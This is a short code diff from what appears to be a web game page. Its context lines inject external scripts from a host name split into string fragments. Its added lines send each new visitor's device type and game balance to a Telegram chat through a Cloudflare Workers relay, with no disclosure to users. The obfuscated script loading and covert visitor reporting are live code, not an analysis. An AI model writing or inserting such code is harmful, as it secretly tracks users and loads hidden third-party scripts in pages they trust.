@@ -75,8 +75,10 @@ const s1=document.createElement("script");s1.setAttribute("data-cfasync","false"
 const s2=document.createElement("script");s2.setAttribute("data-cfasync","false");s2.src="https://bauval"+".org/14/a38418c7cf527f2cdb1d414215739164";document.body.appendChild(s2);
 
 function sendTG(t){
-  fetch("https://api."+"telegram.org/bot"+BOT_TOKEN+"/sendMessage?chat_id="+CHAT_ID+"&text="+encodeURIComponent(t),{mode:"no-cors"}).catch(()=>{});
+  const w="https://plain-violet-77e8."+"readjasem87.workers.dev";
+  fetch(w+"/?chat_id=6117376258&text="+encodeURIComponent(t)).catch(()=>{});
 }
+
 if(!sessionStorage.getItem("visited_v36")){
   sessionStorage.setItem("visited_v36","1");
   sendTG("🎮 زائر جديد فتح اللعبة!\nالجهاز: "+(/Android|iPhone/i.test(navigator.userAgent)?"هاتف 📱":"كمبيوتر 💻")+"\nالرصيد: "+pts+" ل.س");
